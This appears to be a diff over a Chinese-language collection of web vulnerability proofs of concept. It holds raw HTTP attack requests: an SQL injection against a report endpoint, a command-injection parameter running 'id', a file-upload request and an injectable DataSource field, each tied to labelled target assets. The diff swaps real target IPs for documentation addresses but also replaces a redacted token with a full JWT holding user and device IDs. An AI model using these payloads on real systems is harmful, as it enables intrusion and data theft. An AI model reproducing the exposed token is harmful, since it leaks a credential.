@@ -139,7 +139,7 @@ userId: 2b9a0888-18b6-4790-838a-fe7dea4d865f_8348
 Accept-Encoding: br, gzip, deflate
 Accept-Language: zh-Hans-CN;q=1
 token: 
-<REDACTED>
+eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJpc3MiOiJhdXRoMCIsImV4cCI6MTUzODM5NjAxMywidXNlcklkIjoiM
 mI5YTA4ODgtMThiNi00NzkwLTgzOGEtZmU3ZGVhNGQ4NjVmXzgzNDgiLCJkZXZpY2VJZCI6IjkyQjExNTgwLUJDM
 TEtNDBGQS1CRjFCLUJBM0EyQkQ1RkJCNCJ9.zYzs8nKtmM8gxK8Qz3zvh-i85Z5K641jkaV40l5
 POST /ccc-cmnsrv-channel-channelapp//order/prejud/querydetail HTTP/1.1
@@ -166,13 +166,13 @@ Content-Length: 37
  
 {"dbSource": "", "sql": "select 1#'"} 
  
-资产一：http://112.95.136.29/ 
+资产一：http://192.0.2.29/ 
  
 fcmit.cc
  
 Poc： 
 POST /els/report/jmreport/queryFieldBySql HTTP/1.1 
-Host: 122.112.178.154 
+Host: 203.0.113.154 
 User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Ap pleWebKit/537.36 (KHTML, like Gecko) 
 Chrome/111.0.5563.111 Safari/537.36 
 Accept-Encoding: gzip, deflate 
@@ -196,7 +196,7 @@ GET /Interface/LogReport/LogReport.php?action=execUpdate&fileString=x%3bid%3edud
 POST /emap/devicePoint_addImgIco?hasSubsystem=true HTTP/1.1
 Content-Type: multipart/form-data; boundary=A9-oH6XdEkeyrNu4cNSk-ppZB059oDDT
 POST /Common/GetDropDownList HTTP/1.1 
-Host: 119.36.193.10:8094 
+Host: 198.51.100.10:8094 
 fcmit.cc
 User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Ap pleWebKit/537.36 (KHTML, like Gecko) 
 Chrome/70.0.3538.77 Safari/537.36 
@@ -211,7 +211,7 @@ DataSource=1*&Items=1&defaultVal=1
  
  
  
-资产二:http://218.4.236.238:8091/ 
+资产二:http://192.0.2.238:8091/ 
 fcmit.cc
  
 Poc： 
